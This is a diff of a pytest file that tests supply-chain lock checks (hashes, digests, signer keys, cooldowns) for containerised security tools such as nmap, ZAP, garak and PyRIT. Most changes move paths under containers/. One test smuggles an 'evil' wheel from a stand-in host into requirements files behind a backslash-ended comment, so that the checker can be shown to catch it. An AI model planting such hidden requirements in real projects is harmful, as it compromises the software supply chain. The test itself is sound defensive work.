-    assert "agent-scan/tool.lock: agent-scan has no trust row with a build folder in catalog/tools.yaml, so it takes no " \
+    assert "containers/agent-scan/tool.lock: agent-scan has no trust row with a build folder in catalog/tools.yaml, so it takes no " \
            "tool lock" in supply.lock_problems(repo)
 
 
-PYRIT = REPO / "pyrit"
+PYRIT = REPO / "containers/pyrit"
 # The answer that ruled base2048 onto x86_64 alone, the one requirement with a marker.
 BASE2048 = 'base2048==0.1.3 ; platform_machine == "x86_64"'
 
@@ -2178,7 +2178,7 @@ def pyrit_row():
 
 
 def test_the_pyrit_lock_agrees_with_its_pins():
-    # PyRIT builds from pyrit/ with its wheel held by the hash requirements.txt pins for it: 1.2.1, the
+    # PyRIT builds from containers/pyrit/ with its wheel held by the hash requirements.txt pins for it: 1.2.1, the
     # newest release outside the seven day cooldown, the wheel whose SHA-256 was recorded before the build.
     assert supply.locked_folders(REPO)["pyrit"] == "pyrit"
     entry = supply.read_lock("pyrit", REPO)
@@ -2223,11 +2223,11 @@ def test_the_pyrit_lock_holds_no_litellm_no_pytorch_and_no_gpu_package():
     found = sorted(name for name in pinned if supply._normal(name) in ("litellm", "torch", "triton")
                    or supply._normal(name).startswith(("nvidia-", "cuda-")) or "cuda" in supply._normal(name))
     assert found == [], (
-        f"pyrit/requirements.txt pins {found}. The PyRIT image carries no LiteLLM and no PyTorch or GPU package: "
+        f"containers/pyrit/requirements.txt pins {found}. The PyRIT image carries no LiteLLM and no PyTorch or GPU package: "
         "PyRIT reaches its model with its own OpenAI client, through the model pipe. If a later PyRIT release "
         "needs LiteLLM as a hard dependency, pin litellm by hash at or above 1.109.1, garak's floor, in the commit that "
         "bumps PyRIT, and change this test there; a PyTorch requirement takes PyTorch's CPU build by address and hash "
-        "as garak/requirements.txt does, and a CUDA package is a stop.")
+        "as containers/garak/requirements.txt does, and a CUDA package is a stop.")
     for name in ("requirements.in", "requirements.txt", "overrides.txt", "build-requirements.txt", "Dockerfile"):
         text = (PYRIT / name).read_text(encoding="utf-8")
         assert not re.search(r"(?m)index-url|find-links|--index\b|^\s*-[if]\s", text), name
@@ -2258,48 +2258,48 @@ def test_only_base2048_carries_a_marker_and_installs_on_x86_64_alone_through_the
     ('; platform_machine != "x86_64"', True)])
 def test_a_pinned_requirement_may_carry_one_architecture_marker_and_no_other(repo, marker, refused):
     # overrides.txt names the marked line, as a marked line needs, so only the marker's form is judged.
-    path = repo / "pyrit" / "requirements.txt"
+    path = repo / "containers/pyrit" / "requirements.txt"
     text = path.read_text(encoding="utf-8")
     path.write_text(text.replace(BASE2048 + " \\", f"base2048==0.1.3 {marker} \\"), encoding="utf-8")
-    override = repo / "pyrit" / "overrides.txt"
+    override = repo / "containers/pyrit" / "overrides.txt"
     override.write_text(override.read_text(encoding="utf-8").replace(BASE2048, f"base2048==0.1.3 {marker}"), encoding="utf-8")
-    found = supply._hashed_tree(repo / "pyrit", pyrit_row().hosts)
+    found = supply._hashed_tree(repo / "containers/pyrit", pyrit_row().hosts)
     assert bool(found) is refused, found
     if refused:
-        assert found[0].startswith("pyrit/requirements.txt: base2048==0.1.3 is not pinned by version and hash")
+        assert found[0].startswith("containers/pyrit/requirements.txt: base2048==0.1.3 is not pinned by version and hash")
 
 
-MARKED = ("pyrit/requirements.txt: base2048==0.1.3 carries a platform_machine marker that pyrit/overrides.txt does not "
+MARKED = ("containers/pyrit/requirements.txt: base2048==0.1.3 carries a platform_machine marker that containers/pyrit/overrides.txt does not "
           "name on a line of its own, and a requirement installs on one architecture only by such a line")
 
 
 @pytest.mark.parametrize("override", ["no file", "another architecture", "another version"])
 def test_a_marked_requirement_the_override_file_does_not_name_is_refused(repo, override):
     # Before it, a marker on any name==version line of any lock passed; The rule allows the one line
-    # pyrit/overrides.txt names.
-    path = repo / "pyrit" / "overrides.txt"
+    # containers/pyrit/overrides.txt names.
+    path = repo / "containers/pyrit" / "overrides.txt"
     if override == "no file":
         path.unlink()
     else:
         wrong = 'base2048==0.1.3 ; platform_machine == "aarch64"' if override == "another architecture" else BASE2048.replace("0.1.3", "0.1.4")
         path.write_text(path.read_text(encoding="utf-8").replace(BASE2048, wrong), encoding="utf-8")
-    assert supply._hashed_tree(repo / "pyrit", pyrit_row().hosts) == [MARKED]
+    assert supply._hashed_tree(repo / "containers/pyrit", pyrit_row().hosts) == [MARKED]
 
 
 def test_a_marked_requirement_in_the_garak_lock_is_refused(repo):
     # garak has no overrides.txt, so no line of its lock installs on one architecture only.
-    path = repo / "garak" / "requirements.txt"
+    path = repo / "containers/garak" / "requirements.txt"
     text = path.read_text(encoding="utf-8")
     path.write_text(text.replace("accelerate==1.15.0 \\", 'accelerate==1.15.0 ; platform_machine == "x86_64" \\', 1), encoding="utf-8")
-    assert supply._hashed_tree(repo / "garak", garak_row().hosts) == [
-        "garak/requirements.txt: accelerate==1.15.0 carries a platform_machine marker that garak/overrides.txt does not "
+    assert supply._hashed_tree(repo / "containers/garak", garak_row().hosts) == [
+        "containers/garak/requirements.txt: accelerate==1.15.0 carries a platform_machine marker that containers/garak/overrides.txt does not "
         "name on a line of its own, and a requirement installs on one architecture only by such a line"]
 
 
 def test_the_browser_lock_names_playwrights_linux_wheels_and_a_moved_hash_or_base_is_refused(repo):
-    # The catalog names browser/ as Playwright's wrapper, so the folder takes a lock of
-    # the hash-only kind. It names the two Linux wheels of the release by the SHA-256 browser/requirements.txt pins,
-    # and the base image's index digest stays in browser/Dockerfile alone, which the pin check holds to a digest.
+    # The catalog names containers/browser/ as Playwright's wrapper, so the folder takes a lock of
+    # the hash-only kind. It names the two Linux wheels of the release by the SHA-256 containers/browser/requirements.txt pins,
+    # and the base image's index digest stays in containers/browser/Dockerfile alone, which the pin check holds to a digest.
     assert supply.lock_problems(REPO) == []
     entry = supply.read_lock("browser", REPO)
     assert (entry["tool"], entry["folder"], entry["version"]) == ("playwright", "browser", "1.66.1")
@@ -2307,26 +2307,26 @@ def test_the_browser_lock_names_playwrights_linux_wheels_and_a_moved_hash_or_bas
     names = [a["name"] for a in entry["artifacts"]]
     assert names == ["playwright-1.66.1-py3-none-manylinux1_x86_64.whl",
                      "playwright-1.66.1-py3-none-manylinux_2_17_aarch64.manylinux2014_aarch64.whl"]
-    requirements = (REPO / "browser" / "requirements.txt").read_text(encoding="utf-8")
+    requirements = (REPO / "containers/browser" / "requirements.txt").read_text(encoding="utf-8")
     for artifact in entry["artifacts"]:
         assert f"--hash=sha256:{artifact['sha256']}" in requirements
         assert artifact["url"].startswith("https://files.pythonhosted.org/packages/")
         assert artifact["url"].endswith("/" + artifact["name"]) and artifact["size"] > 0
-    [base] = [line.split(" ", 1)[1] for line in (REPO / "browser" / "Dockerfile").read_text(encoding="utf-8").splitlines()
+    [base] = [line.split(" ", 1)[1] for line in (REPO / "containers/browser" / "Dockerfile").read_text(encoding="utf-8").splitlines()
               if line.startswith("FROM ")]
     assert re.fullmatch(rf"mcr\.microsoft\.com/playwright/python:v{re.escape(entry['version'])}-noble@sha256:[0-9a-f]{{64}}",
                         base), base
     # A wheel hash the requirements file does not pin is refused, naming the wheel.
     edit_lock(repo, "browser", lambda e: e["artifacts"][0].update(sha256="0" * 64))
     assert supply.lock_problems(repo) == [
-        "browser/tool.lock: artifact playwright-1.66.1-py3-none-manylinux1_x86_64.whl is not a hash "
-        "browser/requirements.txt pins for playwright==1.66.1"]
+        "containers/browser/tool.lock: artifact playwright-1.66.1-py3-none-manylinux1_x86_64.whl is not a hash "
+        "containers/browser/requirements.txt pins for playwright==1.66.1"]
     write_lock(repo, "browser", supply.read_lock("browser", REPO))
     assert supply.lock_problems(repo) == []
     # A base that is no longer pinned by its digest is refused too, though the lock itself did not move.
-    replace(repo / "browser" / "Dockerfile", base, base.split("@", 1)[0])
+    replace(repo / "containers/browser" / "Dockerfile", base, base.split("@", 1)[0])
     assert supply.lock_problems(repo) == [
-        f"browser/Dockerfile: base {base.split('@', 1)[0]} is not pinned by digest (@sha256), so the build can pull "
+        f"containers/browser/Dockerfile: base {base.split('@', 1)[0]} is not pinned by digest (@sha256), so the build can pull "
         "another image under its tag"]
 
 
@@ -2334,19 +2334,19 @@ def test_the_lock_hash_is_the_sha256_of_its_canonical_bytes_as_binding_encodes_t
     for folder in LOCKED:
         entry = supply.read_lock(folder, REPO)
         assert supply.canonical_lock_bytes(entry) == binding.canonical_bytes(entry)
-        assert supply.lock_sha256(entry) == hashlib.sha256((REPO / folder / supply.LOCK).read_bytes()).hexdigest()
+        assert supply.lock_sha256(entry) == hashlib.sha256((layout.folder(folder, REPO) / supply.LOCK).read_bytes()).hexdigest()
 
 
 def test_a_lock_not_written_canonically_is_refused(repo):
     entry = lock(repo, "nmap")
-    (repo / "nmap" / supply.LOCK).write_text(json.dumps(entry, indent=2), encoding="utf-8")
-    with pytest.raises(supply.LockError, match=r"^nmap/tool\.lock: not canonical JSON"):
+    (repo / "containers/nmap" / supply.LOCK).write_text(json.dumps(entry, indent=2), encoding="utf-8")
+    with pytest.raises(supply.LockError, match=r"^containers/nmap/tool\.lock: not canonical JSON"):
         supply.read_lock("nmap", repo)
 
 
 def test_a_folder_with_a_trust_row_and_no_lock_fails(repo):
-    (repo / "zap" / supply.LOCK).unlink()
-    assert supply.lock_problems(repo) == ["zap/tool.lock: missing; zap has a trust row, so its build folder needs a "
+    (repo / "containers/zap" / supply.LOCK).unlink()
+    assert supply.lock_problems(repo) == ["containers/zap/tool.lock: missing; zap has a trust row, so its build folder needs a "
                                           "tool lock"]
 
 
@@ -2354,47 +2354,47 @@ def test_a_lock_naming_another_signer_than_its_trust_row_fails(repo):
     other = "0" * 40
     edit_lock(repo, "nmap", lambda e: e["signer"].update(identity=other))
     assert supply.lock_problems(repo) == [
-        f"nmap/tool.lock: signer is {{'identity': '{other}', 'kind': 'openpgp'}}, and nmap's trust row pins "
+        f"containers/nmap/tool.lock: signer is {{'identity': '{other}', 'kind': 'openpgp'}}, and nmap's trust row pins "
         "{'identity': '436D66AB9A798425FDA0E3F801AF9F036B9355D0', 'kind': 'openpgp'}"]
     edit_lock(repo, "nmap", lambda e: e["signer"].update(kind="none", identity=""))
-    assert supply.lock_problems(repo)[0].startswith("nmap/tool.lock: signer is {'identity': '', 'kind': 'none'}")
+    assert supply.lock_problems(repo)[0].startswith("containers/nmap/tool.lock: signer is {'identity': '', 'kind': 'none'}")
 
 
 def test_no_lock_names_opa(repo):
     # A build folder named for OPA with a lock of its own.
-    shutil.copytree(repo / "nmap", repo / "opa")
+    shutil.copytree(repo / "containers/nmap", repo / "containers/opa")
     edit_lock(repo, "opa", lambda e: e.update(tool="opa", folder="opa"))
     found = supply.lock_problems(repo)
-    assert "opa/tool.lock: opa has no trust row with a build folder in catalog/tools.yaml, so it takes no tool lock" in found
-    assert any(p.startswith("opa/tool.lock: OPA is Knight's judge") for p in found), found
+    assert "containers/opa/tool.lock: opa has no trust row with a build folder in catalog/tools.yaml, so it takes no tool lock" in found
+    assert any(p.startswith("containers/opa/tool.lock: OPA is Knight's judge") for p in found), found
     # A lock in a third-party folder that names OPA as its tool.
-    shutil.rmtree(repo / "opa")
+    shutil.rmtree(repo / "containers/opa")
     edit_lock(repo, "nmap", lambda e: e.update(tool="open-policy-agent"))
     [problem] = supply.lock_problems(repo)
-    assert problem.startswith("nmap/tool.lock: OPA is Knight's judge")
+    assert problem.startswith("containers/nmap/tool.lock: OPA is Knight's judge")
 
 
 def test_a_lock_in_an_in_house_folder_fails(repo):
-    shutil.copy(repo / "nmap" / supply.LOCK, repo / "guard" / supply.LOCK)
-    assert "guard/tool.lock: guard has no trust row with a build folder in catalog/tools.yaml, so it takes no tool lock" in supply.lock_problems(repo)
+    shutil.copy(repo / "containers/nmap" / supply.LOCK, repo / "sandbox/guard" / supply.LOCK)
+    assert "sandbox/guard/tool.lock: guard has no trust row with a build folder in catalog/tools.yaml, so it takes no tool lock" in supply.lock_problems(repo)
 
 
 PIN_EDITS = {
     "nmap tarball": ("nmap", "Dockerfile", "COPY artifacts/nmap-7.993.tar.bz2 ", "COPY artifacts/nmap-7.992.tar.bz2 ",
-                     "nmap/tool.lock: artifact nmap-7.993.tar.bz2 is not a file nmap/Dockerfile copies from artifacts/"),
+                     "containers/nmap/tool.lock: artifact nmap-7.993.tar.bz2 is not a file containers/nmap/Dockerfile copies from artifacts/"),
     "naabu module": ("naabu", "go.sum", "naabu/v2 v2.7.0 h1:Qx", "naabu/v2 v2.7.0 h1:Rx",
-                     "naabu/tool.lock: artifact module github.com/projectdiscovery/naabu/v2 v2.7.0 is not a line of naabu/go.sum"),
+                     "containers/naabu/tool.lock: artifact module github.com/projectdiscovery/naabu/v2 v2.7.0 is not a line of containers/naabu/go.sum"),
     "zap image": ("zap", "Dockerfile", "zaproxy:2.17.1@sha256:d0fa", "zaproxy:2.17.1@sha256:c0fa",
-                  "zap/tool.lock: artifact image ghcr.io/zaproxy/zaproxy:2.17.1@sha256:d0fa"),
+                  "containers/zap/tool.lock: artifact image ghcr.io/zaproxy/zaproxy:2.17.1@sha256:d0fa"),
     "scrapling wheel": ("crawler", "requirements.txt", "sha256:ac0dff81", "sha256:bc0dff81",
-                        "crawler/tool.lock: artifact scrapling-0.5.4-py3-none-any.whl is not a hash crawler/requirements.txt pins"),
+                        "containers/crawler/tool.lock: artifact scrapling-0.5.4-py3-none-any.whl is not a hash containers/crawler/requirements.txt pins"),
 }
 
 
 @pytest.mark.parametrize("edit", sorted(PIN_EDITS))
 def test_a_lock_that_no_longer_matches_its_folders_pin_fails(repo, edit):
     folder, name, old, new, message = PIN_EDITS[edit]
-    replace(repo / folder / name, old, new)
+    replace(layout.folder(folder, repo) / name, old, new)
     found = supply.lock_problems(repo)
     assert len(found) == 1 and found[0].startswith(message), found
 
@@ -2404,7 +2404,7 @@ def test_an_artifact_on_a_host_its_trust_row_does_not_name_fails(repo):
         entry["artifacts"][0]["url"] = entry["artifacts"][0]["url"].replace("https://nmap.org/", "https://mirror.example.com/")
 
     edit_lock(repo, "nmap", move)
-    assert supply.lock_problems(repo) == ["nmap/tool.lock: mirror.example.com is not one of the hosts nmap's trust row "
+    assert supply.lock_problems(repo) == ["containers/nmap/tool.lock: mirror.example.com is not one of the hosts nmap's trust row "
                                           "names (nmap.org)"]
 
 
@@ -2418,11 +2418,11 @@ def test_an_openpgp_locks_version_must_be_in_its_artifact_and_signature_names(re
         e["signature"] = "https://nmap.org/dist/sigs/nmap-7.80.tar.bz2.asc"
 
     edit_lock(repo, "nmap", to_780)
-    replace(repo / "nmap" / "Dockerfile", "COPY artifacts/nmap-7.993.tar.bz2 /src/nmap.tar.bz2",
+    replace(repo / "containers/nmap" / "Dockerfile", "COPY artifacts/nmap-7.993.tar.bz2 /src/nmap.tar.bz2",
             "COPY artifacts/nmap-7.80.tar.bz2 /src/nmap.tar.bz2")
     assert supply.lock_problems(repo) == [
-        "nmap/tool.lock: artifact nmap-7.80.tar.bz2 does not carry the lock's version 7.993 in its file name",
-        "nmap/tool.lock: the detached signature nmap-7.80.tar.bz2.asc does not carry the lock's version 7.993 in its "
+        "containers/nmap/tool.lock: artifact nmap-7.80.tar.bz2 does not carry the lock's version 7.993 in its file name",
+        "containers/nmap/tool.lock: the detached signature nmap-7.80.tar.bz2.asc does not carry the lock's version 7.993 in its "
         "file name"]
     # The fetch path refuses the same mismatch, naming the version and the artifact.
     entry = lock(repo, "nmap")
@@ -2438,7 +2438,7 @@ def test_an_openpgp_locks_version_must_be_in_its_artifact_and_signature_names(re
 def _versions(version: str, name: str) -> list[str]:
     entry = {"tool": "nmap", "version": version, "artifacts": [{"name": name}],
              "signature": f"https://nmap.org/dist/sigs/{name}.asc"}
-    return supply._file_versions("nmap/tool.lock", entry)
+    return supply._file_versions("containers/nmap/tool.lock", entry)
 
 
 @pytest.mark.parametrize(("version", "name"), [("7.993", "nmap-7.993.tar.bz2"), ("7.80", "nmap-7.80.tar.bz2"),
@@ -2461,8 +2461,8 @@ def test_an_openpgp_file_name_with_the_version_anywhere_but_after_the_tool_name_
     # with the tool's, so another tool's file, zenmap's for nmap, does not pass. The version is matched as text, so
     # the dot in 7.993 matches only a dot, never the x of nmap-7x993.
     assert _versions(version, name) == [
-        f"nmap/tool.lock: artifact {name} does not carry the lock's version {version} in its file name",
-        f"nmap/tool.lock: the detached signature {name}.asc does not carry the lock's version {version} in its file "
+        f"containers/nmap/tool.lock: artifact {name} does not carry the lock's version {version} in its file name",
+        f"containers/nmap/tool.lock: the detached signature {name}.asc does not carry the lock's version {version} in its file "
         "name"]
 
 
@@ -2471,16 +2471,16 @@ def test_an_openpgp_file_name_that_ends_at_the_version_fails():
     # version, fails even when its signature, nmap-7.993.tar.bz2.asc, passes.
     entry = {"tool": "nmap", "version": "7.993", "artifacts": [{"name": "nmap-7.993"}],
              "signature": "https://nmap.org/dist/sigs/nmap-7.993.tar.bz2.asc"}
-    assert supply._file_versions("nmap/tool.lock", entry) == [
-        "nmap/tool.lock: artifact nmap-7.993 does not carry the lock's version 7.993 in its file name"]
+    assert supply._file_versions("containers/nmap/tool.lock", entry) == [
+        "containers/nmap/tool.lock: artifact nmap-7.993 does not carry the lock's version 7.993 in its file name"]
 
 
 def test_an_openpgp_lock_whose_version_is_a_dotted_prefix_of_the_files_fails(repo):
     # Version 7 against the 7.993 tarball passed check_repo and the fetch.
     edit_lock(repo, "nmap", lambda e: e.update(version="7"))
     assert supply.lock_problems(repo) == [
-        "nmap/tool.lock: artifact nmap-7.993.tar.bz2 does not carry the lock's version 7 in its file name",
-        "nmap/tool.lock: the detached signature nmap-7.993.tar.bz2.asc does not carry the lock's version 7 in its "
+        "containers/nmap/tool.lock: artifact nmap-7.993.tar.bz2 does not carry the lock's version 7 in its file name",
+        "containers/nmap/tool.lock: the detached signature nmap-7.993.tar.bz2.asc does not carry the lock's version 7 in its "
         "file name"]
     row = {r.tool: r for r in supply.trust_rows(repo)}["nmap"]
     with pytest.raises(supply.FetchError, match=r"nmap-7\.993\.tar\.bz2 does not carry the lock's version 7 "):
@@ -2489,12 +2489,12 @@ def test_an_openpgp_lock_whose_version_is_a_dotted_prefix_of_the_files_fails(rep
 
 def test_a_signed_folder_whose_dockerfile_fetches_its_tool_itself_fails(repo):
     # The image build must not fetch the tarball: only the host fetch checks its signature against the pinned key.
-    replace(repo / "nmap" / "Dockerfile", "COPY artifacts/nmap-7.993.tar.bz2 /src/nmap.tar.bz2",
+    replace(repo / "containers/nmap" / "Dockerfile", "COPY artifacts/nmap-7.993.tar.bz2 /src/nmap.tar.bz2",
             "ADD --checksum=sha256:270e55f04915bfcecb5db8feb959d4c5ba86a48c094520a4f1c07571e1c79c59 "
             "https://nmap.org/dist/nmap-7.993.tar.bz2 /src/nmap.tar.bz2")
     assert supply.lock_problems(repo) == [
-        "nmap/tool.lock: artifact nmap-7.993.tar.bz2 is not a file nmap/Dockerfile copies from artifacts/",
-        "nmap/Dockerfile: ADD fetches https://nmap.org/dist/nmap-7.993.tar.bz2 during the build; Knight fetches and "
+        "containers/nmap/tool.lock: artifact nmap-7.993.tar.bz2 is not a file containers/nmap/Dockerfile copies from artifacts/",
+        "containers/nmap/Dockerfile: ADD fetches https://nmap.org/dist/nmap-7.993.tar.bz2 during the build; Knight fetches and "
         "verifies each artifact on the host (supply.fetch) and the Dockerfile copies it from artifacts/"]
 
 
@@ -2517,19 +2517,19 @@ MALFORMED = {
 def test_a_malformed_lock_is_refused(repo, case):
     change, message = MALFORMED[case]
     edit_lock(repo, "nmap", change)
-    with pytest.raises(supply.LockError, match=r"^nmap/tool\.lock: ") as raised:
+    with pytest.raises(supply.LockError, match=r"^containers/nmap/tool\.lock: ") as raised:
         supply.read_lock("nmap", repo)
     assert message in str(raised.value)
     assert any(message in p for p in supply.lock_problems(repo))
 
 
 def test_a_lock_holding_one_key_twice_or_a_symbolic_link_is_refused(repo):
-    raw = (repo / "nmap" / supply.LOCK).read_bytes()
-    (repo / "nmap" / supply.LOCK).write_bytes(raw[:-1] + b',"tool":"nmap"}')
+    raw = (repo / "containers/nmap" / supply.LOCK).read_bytes()
+    (repo / "containers/nmap" / supply.LOCK).write_bytes(raw[:-1] + b',"tool":"nmap"}')
     with pytest.raises(supply.LockError, match="duplicate key 'tool'"):
         supply.read_lock("nmap", repo)
-    (repo / "nmap" / supply.LOCK).unlink()
-    (repo / "nmap" / supply.LOCK).symlink_to(repo / "naabu" / supply.LOCK)
+    (repo / "containers/nmap" / supply.LOCK).unlink()
+    (repo / "containers/nmap" / supply.LOCK).symlink_to(repo / "containers/naabu" / supply.LOCK)
     with pytest.raises(supply.LockError, match="is a symbolic link"):
         supply.read_lock("nmap", repo)
 
@@ -2612,16 +2612,16 @@ UNREAD = {
 @pytest.mark.parametrize("shape", UNREAD)
 def test_a_build_folder_of_any_kind_holds_no_word_its_checks_would_pass_over(tmp_path, kind, shape):
     text, said = UNREAD[shape]
-    (tmp_path / "lab-tool").mkdir()
-    (tmp_path / "lab-tool" / "Dockerfile").write_bytes(text.encode("utf-8"))
+    (tmp_path / "containers/lab-tool").mkdir(parents=True)
+    (tmp_path / "containers/lab-tool" / "Dockerfile").write_bytes(text.encode("utf-8"))
     row = supply.TrustRow("lab-tool", kind, "", "", "", b"", ("downloads.example.com",), ("x",), 7)
     entry = {"tool": "lab-tool", "version": "1", "signer": {"kind": kind, "identity": ""}, "signature": "", "artifacts": []}
-    problems = supply.pin_problems(tmp_path / "lab-tool", entry, row)
-    assert any(problem.startswith("lab-tool/Dockerfile:") and said in problem for problem in problems), problems
+    problems = supply.pin_problems(tmp_path / "containers/lab-tool", entry, row)
+    assert any(problem.startswith("containers/lab-tool/Dockerfile:") and said in problem for problem in problems), problems
 
 
 def test_the_words_of_an_honest_dockerfile_are_read_and_a_folder_with_no_lock_is_too(repo):
-    folder = repo / "lab-tool"
+    folder = repo / "containers/lab-tool"
     folder.mkdir()
     honest = ("# a comment\n\nARG BASE=x\nFROM base AS one\nLABEL a=b\nENV A=1 \\\n    ONBUILD=2\n# cafe, a word's mark\n\nWORKDIR /opt\nADD https://downloads.example.com/a/x /x\n  COPY --chmod=0444 ./x ../y ./\nCOPY [\"x y\", \"/x\"]\nRUN --mount=type=cache,target=/c true \\\n  && SHELL=1 echo \"$HOME\" //x\n"
               "USER 65532\nENTRYPOINT [\"/x\"]\nCMD []\n")
@@ -2629,19 +2629,19 @@ def test_the_words_of_an_honest_dockerfile_are_read_and_a_folder_with_no_lock_is
     assert supply.unread_words(folder) == [] and supply.lock_problems(repo) == []
     # Knight's own tools and a tool's second image hold no tool lock; the same words are asked of them.
     (folder / "Dockerfile").write_text(honest + "ONBUILD RUN true\n", encoding="utf-8")
-    with (repo / "zap-active" / "Dockerfile").open("a", encoding="utf-8") as f:
+    with (repo / "containers/zap-active" / "Dockerfile").open("a", encoding="utf-8") as f:
         f.write('SHELL ["/bin/sh"]\n')
     problems = supply.lock_problems(repo)
     assert [problem.partition(", which")[0] for problem in problems] == [
-        "lab-tool/Dockerfile:19: begins with 'ONBUILD'", f"zap-active/Dockerfile:{len((repo / 'zap-active' / 'Dockerfile').read_text().splitlines())}: begins with 'SHELL'"]
+        "containers/lab-tool/Dockerfile:19: begins with 'ONBUILD'", f"containers/zap-active/Dockerfile:{len((repo / 'containers/zap-active' / 'Dockerfile').read_text().splitlines())}: begins with 'SHELL'"]
 
 
 def test_a_dockerfile_that_is_not_utf_8_is_named_in_a_folder_with_no_lock_too(repo):
     # With a lock the checks of its kind could not read the file and said so; with none nobody did.
-    with (repo / "zap-active" / "Dockerfile").open("ab") as f:
+    with (repo / "containers/zap-active" / "Dockerfile").open("ab") as f:
         f.write(b"# caf\xe9\nONBUILD RUN true\n")
     [problem] = supply.lock_problems(repo)
-    assert problem.startswith("zap-active/Dockerfile: is not UTF-8, so no check of build folders reads it")
+    assert problem.startswith("containers/zap-active/Dockerfile: is not UTF-8, so no check of build folders reads it")
 
 
 @pytest.mark.parametrize("folder", ["zap", "garak"])
@@ -2651,20 +2651,20 @@ def test_a_dockerfile_that_is_not_utf_8_is_named_in_a_folder_with_no_lock_too(re
 ], ids=["a program", "an address", "a base"])
 def test_a_word_cut_over_two_lines_is_read_whole_as_docker_reads_it(repo, folder, lines, said):
     # The checks put a space where Docker puts nothing, so none of the three was seen. zap is held by a digest, garak by hashes.
-    path = repo / folder / "Dockerfile"
+    path = layout.folder(folder, repo) / "Dockerfile"
     path.write_text(path.read_text(encoding="utf-8").rstrip("\n") + "\n" + lines, encoding="utf-8")
     problems = supply.lock_problems(repo)
-    assert any(problem.startswith(f"{folder}/Dockerfile") and said in problem for problem in problems), problems
+    assert any(problem.startswith(f"{layout.place(folder)}/Dockerfile") and said in problem for problem in problems), problems
 
 
 @pytest.mark.parametrize(("folder", "file"), [("garak", "requirements.txt"), ("pyrit", "requirements.txt"), ("pyrit", "overrides.txt")])
 def test_a_comment_that_ends_in_a_backslash_hides_no_requirement(repo, folder, file):
     # pip installs the wheel, from a host no trust row names, and the check read one long comment.
-    path = repo / folder / file
+    path = layout.folder(folder, repo) / file
     kept = path.read_text(encoding="utf-8").rstrip("\n")
     evil = f"evil @ https://lab-canary.example.test/evil-1.0-py3-none-any.whl --hash=sha256:{'c' * 64}\n"
     path.write_text(f"{kept}\n  # note \\\n{evil}", encoding="utf-8")
-    said = f"{folder}/{file}:{len(kept.splitlines()) + 1}: a comment that ends in a backslash"
+    said = f"{layout.place(folder)}/{file}:{len(kept.splitlines()) + 1}: a comment that ends in a backslash"
     assert any(problem.startswith(said) for problem in supply.lock_problems(repo)), supply.lock_problems(repo)
 
 
@@ -2676,13 +2676,13 @@ def test_check_tool_locks_refuses_what_lock_problems_refuses_and_an_untracked_lo
     mod.check_tool_locks(errors)
     assert errors == []
     edit_lock(repo, "zap", lambda e: e.update(version="2.17.2"))
-    (repo / "naabu" / supply.LOCK).unlink()
+    (repo / "containers/naabu" / supply.LOCK).unlink()
     gitrepo.stage(repo, ".")
-    shutil.copy(REPO / "naabu" / supply.LOCK, repo / "naabu" / supply.LOCK)
+    shutil.copy(REPO / "containers/naabu" / supply.LOCK, repo / "containers/naabu" / supply.LOCK)
     errors = []
     mod.check_tool_locks(errors)
-    assert errors == ["naabu/tool.lock: not tracked by git; commit it with the folder it locks",
-                      "zap/tool.lock: version 2.17.2 is not the tag of the image it names, 2.17.1"]
+    assert errors == ["containers/naabu/tool.lock: not tracked by git; commit it with the folder it locks",
+                      "containers/zap/tool.lock: version 2.17.2 is not the tag of the image it names, 2.17.1"]
 
 
 # scripts/check_repo.py reports a lock of a tool exempt by
@@ -2713,9 +2713,9 @@ def test_check_tool_locks_reports_an_exempt_lock_released_inside_its_cooldown(re
     want = []
     for name in EXEMPT_FOLDERS:
         tool, days = LOCKED[name], rows[LOCKED[name]].cooldown_days
-        want.append(f"{name}/{supply.LOCK}: {tool} {lock(repo, name)['version']} came out on {today}, under the {days}-day "
+        want.append(f"{layout.place(name)}/{supply.LOCK}: {tool} {lock(repo, name)['version']} came out on {today}, under the {days}-day "
                     f"cooldown its trust row sets; it can be fetched from {today + datetime.timedelta(days=days)}")
-    assert _check_released(repo, monkeypatch, today, today) == want
+    assert _check_released(repo, monkeypatch, today, today) == sorted(want)
 
 
 def test_check_tool_locks_takes_an_exempt_lock_on_the_day_its_cooldown_ends(repo, monkeypatch):
@@ -2731,7 +2731,7 @@ def test_a_lock_in_a_folder_the_catalog_no_longer_names_for_its_tool_fails(repo)
     doc = yaml.safe_load(path.read_text(encoding="utf-8"))
     doc["catalog"]["tools"]["zap"]["wrapper"] = "zap2/"
     path.write_text(yaml.safe_dump(doc, sort_keys=False), encoding="utf-8")
-    assert "zap/tool.lock: zap has no trust row with a build folder in catalog/tools.yaml, so it takes no tool lock" in supply.lock_problems(repo)
+    assert "containers/zap/tool.lock: zap has no trust row with a build folder in catalog/tools.yaml, so it takes no tool lock" in supply.lock_problems(repo)
 
 
 # --- the machine lock: a row in the Knight home replaces a folder's committed lock ---------------
@@ -2882,7 +2882,7 @@ def test_a_machine_lock_that_moved_after_the_hash_was_taken_refuses_before_any_b
 
 
 # --- https through the paced send ---------------------------
-# Each test below failed before it: garak/run took no --scheme, wrote an http uri alone, and its paced send used
+# Each test below failed before it: containers/garak/run took no --scheme, wrote an http uri alone, and its paced send used
 # whatever verify garak passed, so requests read certifi's store. A test authority stands in for the image's bundle
 # (run.BUNDLE), and a TLS stand-in serves a leaf it signed; it reads a request only after its handshake completed.
 
@@ -3070,7 +3070,7 @@ def test_an_http_run_prints_no_knight_tls_line_and_an_https_host_header_leaves_o
 
 def test_garak_run_shares_mcp_calls_tables_and_tls_facts_block():
     run = load_garak_run()
-    spec = importlib.util.spec_from_file_location("mcp_call_tables", REPO / "mcp-call" / "mcp_call.py")
+    spec = importlib.util.spec_from_file_location("mcp_call_tables", REPO / "containers/mcp-call" / "mcp_call.py")
     before = sys.dont_write_bytecode
     sys.dont_write_bytecode = True
     try:
@@ -3087,7 +3087,7 @@ def test_garak_run_shares_mcp_calls_tables_and_tls_facts_block():
         start = text.index("# --- The TLS facts every https client of Knight's records")
         return text[start:text.index("# --- end of the TLS facts block", start)]
 
-    assert block_of(GARAK / "run") == block_of(REPO / "mcp-call" / "mcp_call.py")
+    assert block_of(GARAK / "run") == block_of(REPO / "containers/mcp-call" / "mcp_call.py")
 
 
 # On the lab network the client reads the pinned bundle with the lab authority after it, and
@@ -3101,7 +3101,7 @@ def test_the_lab_bundles_name_constraint_holds_in_this_client(garak_requests, mo
     assert case.verdicts(lambda: run.tls_context(run.Peers())) == (None, 47)
 
 
-# garak/run's summary of several handshakes.
+# containers/garak/run's summary of several handshakes.
 def test_garaks_summary_of_several_handshakes_is_the_one_every_client_gives(garak_requests):
     from tlsstandin import SEVERAL, summary_holds
 
